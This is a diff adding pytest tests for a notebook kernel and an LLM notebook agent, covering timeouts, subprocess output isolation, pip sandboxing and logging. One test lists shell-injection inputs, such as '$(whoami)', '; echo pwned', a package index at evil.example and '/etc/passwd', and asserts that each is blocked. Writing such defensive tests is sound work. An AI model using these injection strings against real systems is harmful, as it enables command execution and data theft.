@@ -231,14 +231,26 @@ def test_kernel_captures_stderr_and_matplotlib_png_output():
 def test_kernel_timeout_recycles_cleanly():
     sid = "colab_test_timeout_01"
     try:
+        # Define a variable before timeout to verify graceful SIGINT preserves kernel state
+        r0 = colab_kernel_manager.execute_cell(sid, "kept_var = 42")
+        assert r0["status"] == "ok"
+
         res = colab_kernel_manager.execute_cell(sid, "import time\ntime.sleep(5)", timeout_sec=1)
         assert res["status"] == "timeout"
         err_outs = [o for o in res["outputs"] if o["output_type"] == "error"]
         assert err_outs and err_outs[0]["ename"] == "TimeoutError"
+        assert "variables were preserved" in err_outs[0]["evalue"]
 
-        # Kernel should auto-recover on next execution
-        r_next = colab_kernel_manager.execute_cell(sid, "1 + 1")
+        # Kernel should preserve prior variables on graceful interrupt
+        r_next = colab_kernel_manager.execute_cell(sid, "kept_var + 1")
         assert r_next["status"] == "ok"
+        assert any("43" in str(o.get("data", {}).get("text/plain", "")) for o in r_next["outputs"])
+
+        # Training-loop cells auto-extend default timeout to TRAIN_CELL_TIMEOUT_SEC
+        from backend.colab_kernel_service import DEFAULT_CELL_TIMEOUT_SEC, TRAIN_CELL_TIMEOUT_SEC, _resolve_cell_timeout
+        assert _resolve_cell_timeout("custom_cnn, h = train_model(custom_cnn, 'CNN', epochs=10)", DEFAULT_CELL_TIMEOUT_SEC) == TRAIN_CELL_TIMEOUT_SEC
+        assert _resolve_cell_timeout("loss.backward()\noptimizer.step()", DEFAULT_CELL_TIMEOUT_SEC) == TRAIN_CELL_TIMEOUT_SEC
+        assert _resolve_cell_timeout("model.fit(X, y)", 30) == 30
     finally:
         ks = colab_kernel_manager._sessions.pop(sid, None)
         if ks:
@@ -672,7 +684,240 @@ def test_notebook_agent_stream_executes_auto_repairs_nan_and_enforces_rbac(monke
         cells_out = done_evts[0]["notebook_json"]["cells"]
         assert len(cells_out) == 3
         assert "20.0" in "".join(cells_out[2]["source"])
+        persisted_rec = db_manager.get_assignment_by_id(sid)
+        persisted_chat = (persisted_rec or {}).get("chat_history") or []
+        assert len(persisted_chat) >= 2
+        assert persisted_chat[0]["role"] == "user"
+        assert "Solve Task 1a" in persisted_chat[0]["content"]
+        assert persisted_chat[-1]["role"] == "assistant"
+        assert "Executed" in persisted_chat[-1]["content"]
     finally:
         ks = colab_kernel_manager._sessions.pop(sid, None)
         if ks:
             ks.shutdown()
+
+
+def test_kernel_subprocess_raw_fd1_does_not_corrupt_protocol():
+    sid = "colab_test_fd1_isolation_01"
+    try:
+        # Cell 1: child process writes raw non-JSON text directly to OS fd 1
+        res1 = colab_kernel_manager.execute_cell(
+            sid,
+            "import subprocess, sys\n"
+            "subprocess.check_call([sys.executable, '-c', 'print(\"RAW FD1 NOISE\\\\nNOT JSON\")'])\n"
+            "x = 42\n"
+            "print('py_ok', x)\n",
+        )
+        assert res1["status"] == "ok"
+        out1 = "".join("".join(o.get("text", [])) for o in res1["outputs"] if o["output_type"] == "stream")
+        assert "py_ok 42" in out1
+
+        # Cell 2: failing subprocess writing to raw fd 1 must report CalledProcessError cleanly
+        res2 = colab_kernel_manager.execute_cell(
+            sid,
+            "import subprocess, sys\n"
+            "subprocess.check_call([sys.executable, '-c', 'import sys; print(\"ERR NOISE\"); sys.exit(1)'])\n",
+        )
+        assert res2["status"] == "error"
+        assert res2["outputs"][-1]["ename"] == "CalledProcessError"
+
+        # Cell 3: streaming execution after noisy/failing subprocesses must stay in sync (no KernelProtocolError)
+        stream_events = list(colab_kernel_manager.execute_cell_stream(sid, "print('still_alive', x + 1)\nx + 1"))
+        done = [e for e in stream_events if e.get("type") == "done"]
+        assert len(done) == 1
+        assert done[0]["status"] == "ok"
+        res_outs = [o for o in done[0]["outputs"] if o["output_type"] == "execute_result"]
+        assert res_outs and res_outs[0]["data"]["text/plain"] == "43"
+    finally:
+        ks = colab_kernel_manager._sessions.pop(sid, None)
+        if ks:
+            ks.shutdown()
+
+
+def test_notebook_agent_injects_sandbox_and_installed_packages_context(monkeypatch):
+    from backend.assignment_studio_service import colab_cell_assist, colab_notebook_chat
+    from backend.colab_kernel_service import get_kernel_environment_context
+    from backend.notebook_agent_service import (
+        generate_group_scaffolding,
+        plan_notebook_task_groups,
+        repair_failed_code_cell,
+    )
+
+    # Default mode: arbitrary shell magics disabled, safe %pip install enabled
+    monkeypatch.setenv("COLAB_ALLOW_SHELL_MAGICS", "false")
+    monkeypatch.setenv("COLAB_ALLOW_PIP_INSTALL", "true")
+    env_ctx = get_kernel_environment_context()
+    assert "KERNEL SANDBOX & INSTALLED PACKAGES:" in env_ctx
+    assert "Safe `%pip install <package>`" in env_ctx
+    assert "numpy" in env_ctx
+    assert "scikit-learn" in env_ctx
+
+    # Strict mode: both shell magics and pip disabled
+    monkeypatch.setenv("COLAB_ALLOW_PIP_INSTALL", "false")
+    strict_ctx = get_kernel_environment_context()
+    assert "DISABLED by sandbox policy" in strict_ctx
+    monkeypatch.setenv("COLAB_ALLOW_PIP_INSTALL", "true")
+
+    seen_prompts = []
+
+    def fake_call_llm(system_prompt="", user_prompt="", **kwargs):
+        seen_prompts.append((system_prompt, user_prompt))
+        if "Execution Planner" in system_prompt:
+            return json.dumps({"groups": [{"id": "step_1", "title": "Task 1", "goal": "Train MLP", "needs_written_explanation": False}]})
+        if "debugging a Python cell" in system_prompt or "Colab Cell Co-Pilot" in system_prompt:
+            return json.dumps({"explanation": "Install missing package.", "updated_source": "%pip install -q torch\nimport torch"})
+        if "Colab AI Assistant" in system_prompt:
+            return json.dumps({"reply": "Here you go.", "actions": []})
+        return json.dumps({"cells": [{"cell_type": "code", "source": "import numpy as np\nprint(np.__name__)"}]})
+
+    monkeypatch.setattr("backend.notebook_agent_service._call_studio_llm", fake_call_llm)
+    monkeypatch.setattr("backend.assignment_studio_service._call_studio_llm", fake_call_llm)
+    monkeypatch.setattr("backend.assignment_studio_service.append_studio_chat_message", lambda *a, **k: None)
+
+    groups = plan_notebook_task_groups("AI in Healthcare", "Build a classifier", "", "Empty", 4, "gemini-4-carbon", "req1", [], env_ctx=env_ctx)
+    assert len(groups) == 1
+    cells = generate_group_scaffolding("AI in Healthcare", groups[0], "Build a classifier", "", "", "Empty", "gemini-4-carbon", "req1", [], env_ctx=env_ctx)
+    assert len(cells) == 1
+    fixed = repair_failed_code_cell("AI in Healthcare", "import torch", "ModuleNotFoundError: No module named 'torch'", "Build a classifier", "", "Empty", "gemini-4-carbon", "req1", [], env_ctx=env_ctx)
+    assert "%pip install -q torch" in fixed
+    assist_res = colab_cell_assist("sess_env_1", "AI in Healthcare", "import torch", action="fix", error_traceback="ModuleNotFoundError: No module named 'torch'")
+    assert "%pip install -q torch" in assist_res["updated_source"]
+    chat_res = colab_notebook_chat("sess_env_1", "AI in Healthcare", "Help me run torch", chat_history=[], cells=[])
+    assert chat_res["reply"] == "Here you go."
+
+    assert len(seen_prompts) == 5
+    for _, usr_p in seen_prompts:
+        assert "KERNEL SANDBOX & INSTALLED PACKAGES:" in usr_p
+        assert "Safe `%pip install <package>`" in usr_p
+
+
+def test_kernel_sandbox_allows_safe_pip_and_blocks_shell_injection(monkeypatch):
+    monkeypatch.setenv("COLAB_ALLOW_SHELL_MAGICS", "false")
+    monkeypatch.setenv("COLAB_ALLOW_PIP_INSTALL", "true")
+    sid = "colab_test_safe_pip_sandbox_01"
+    try:
+        # 1. Arbitrary shell commands must still raise PermissionError
+        res_shell = colab_kernel_manager.execute_cell(sid, "!echo pwned")
+        assert res_shell["status"] == "error"
+        assert res_shell["outputs"][-1]["ename"] == "PermissionError"
+
+        res_bash = colab_kernel_manager.execute_cell(sid, "%%bash\necho pwned")
+        assert res_bash["status"] == "error"
+        assert res_bash["outputs"][-1]["ename"] == "PermissionError"
+
+        # 2. Shell injection and disallowed pip flags/paths must raise PermissionError
+        for bad_cmd in (
+            "!pip install numpy; echo pwned",
+            "%pip install $(whoami)",
+            "%pip install -e .",
+            "%pip install --index-url https://evil.example/simple foo",
+            "%pip install /etc/passwd",
+            "%pip install git+https://github.com/example/repo.git",
+        ):
+            res_bad = colab_kernel_manager.execute_cell(sid, bad_cmd)
+            assert res_bad["status"] == "error", f"Expected PermissionError for {bad_cmd}"
+            assert res_bad["outputs"][-1]["ename"] == "PermissionError", f"Expected PermissionError for {bad_cmd}"
+
+        # 3. Safe %pip install passes sandbox validation and invokes subprocess.Popen with shell=False + --target
+        res_safe = colab_kernel_manager.execute_cell(
+            sid,
+            "import io as _io, subprocess as _sp\n"
+            "_captured = []\n"
+            "class _FakePopen:\n"
+            "    def __init__(self, argv, **kw):\n"
+            "        _captured.append((argv, kw.get('shell')))\n"
+            "        self.stdout = _io.StringIO('Collecting ls-demo-pkg>=2.0\\nSuccessfully installed ls-demo-pkg\\n')\n"
+            "        self.stderr = _io.StringIO('')\n"
+            "        self.returncode = 0\n"
+            "    def wait(self, timeout=None):\n"
+            "        return 0\n"
+            "_orig_popen = _sp.Popen\n"
+            "_sp.Popen = _FakePopen\n"
+            "try:\n"
+            "    %pip install -q ls-demo-pkg>=2.0\n"
+            "finally:\n"
+            "    _sp.Popen = _orig_popen\n"
+            "print('CAPTURED:', _captured[0][1], ' '.join(_captured[0][0]))\n",
+        )
+        assert res_safe["status"] == "ok", f"Safe pip install failed: {res_safe}"
+        out_txt = "".join("".join(o.get("text", [])) for o in res_safe["outputs"] if o["output_type"] == "stream")
+        assert "CAPTURED: False" in out_txt
+        assert "-m pip install" in out_txt
+        assert "ls-demo-pkg>=2.0 --target" in out_txt
+        assert "[pip] Installing ls-demo-pkg>=2.0..." in out_txt
+        assert "Successfully installed ls-demo-pkg" in out_txt
+    finally:
+        ks = colab_kernel_manager._sessions.pop(sid, None)
+        if ks:
+            ks.shutdown()
+
+
+def test_pip_install_skips_already_satisfied_and_uses_shared_cache_and_extended_timeout(monkeypatch, caplog):
+    from backend.colab_kernel_service import (
+        COLAB_PIP_CACHE_DIR,
+        DEFAULT_CELL_TIMEOUT_SEC,
+        PIP_CELL_TIMEOUT_SEC,
+        _build_kernel_env,
+        _resolve_cell_timeout,
+    )
+    import backend.colab_kernel_service as cks
+
+    # 1. Timeout auto-extension for pip cells only when using default timeout
+    assert _resolve_cell_timeout("!pip install -q medmnist torchsummary\nimport os", DEFAULT_CELL_TIMEOUT_SEC) == PIP_CELL_TIMEOUT_SEC
+    assert _resolve_cell_timeout("%pip install torch", 25) == 25
+    assert _resolve_cell_timeout("print('hello')", DEFAULT_CELL_TIMEOUT_SEC) == DEFAULT_CELL_TIMEOUT_SEC
+
+    # 2. Shared PIP_CACHE_DIR in kernel env
+    env = _build_kernel_env("/tmp/lecturescribe_colab/test_cache_env_check")
+    assert env["PIP_CACHE_DIR"] == COLAB_PIP_CACHE_DIR
+
+    # 3. Pre-installed package (numpy) is skipped immediately without invoking Popen
+    sid = "colab_test_pip_skip_and_logs_01"
+    monkeypatch.setattr(cks, "EXEC_HEARTBEAT_LOG_SEC", 0.25)
+    caplog.set_level("INFO", logger="lecturescribe.colab_kernel")
+    try:
+        res_skip = colab_kernel_manager.execute_cell(
+            sid,
+            "import subprocess as _sp\n"
+            "_called = False\n"
+            "def _fail_popen(*a, **kw):\n"
+            "    global _called; _called = True\n"
+            "    raise AssertionError('Popen should not be called for already-installed numpy')\n"
+            "_orig = _sp.Popen\n"
+            "_sp.Popen = _fail_popen\n"
+            "try:\n"
+            "    !pip install -q numpy\n"
+            "finally:\n"
+            "    _sp.Popen = _orig\n"
+            "print('POPEN_CALLED:', _called)\n",
+        )
+        assert res_skip["status"] == "ok", f"Skip test failed: {res_skip}"
+        out_txt = "".join("".join(o.get("text", [])) for o in res_skip["outputs"] if o["output_type"] == "stream")
+        assert "[pip] Already satisfied in runtime: numpy" in out_txt
+        assert "POPEN_CALLED: False" in out_txt
+
+        # 4. Streaming cell emits heartbeat log while running and structured start/done logs
+        events = list(colab_kernel_manager.execute_cell_stream(sid, "import time\ntime.sleep(0.45)\nprint('heartbeat_ok')"))
+        done = [e for e in events if e.get("type") == "done"]
+        assert done and done[0]["status"] == "ok"
+        assert any("state=exec_start" in rec.message for rec in caplog.records)
+        assert any("state=exec_heartbeat" in rec.message for rec in caplog.records)
+        assert any("state=exec_done" in rec.message for rec in caplog.records)
+
+        # 5. Carriage-return progress bars (tqdm) collapse cleanly to the final state per line
+        res_cr = colab_kernel_manager.execute_cell(
+            sid,
+            "import sys\nsys.stderr.write('  0%|   |\\r 50%|###|\\r100%|###| 19.7M/19.7M\\n')\n",
+        )
+        assert res_cr["status"] == "ok"
+        stderr_txt = "".join(
+            "".join(o.get("text", []))
+            for o in res_cr["outputs"]
+            if o["output_type"] == "stream" and o.get("name") == "stderr"
+        )
+        assert stderr_txt == "100%|###| 19.7M/19.7M\n"
+    finally:
+        ks = colab_kernel_manager._sessions.pop(sid, None)
+        if ks:
+            ks.shutdown()
+
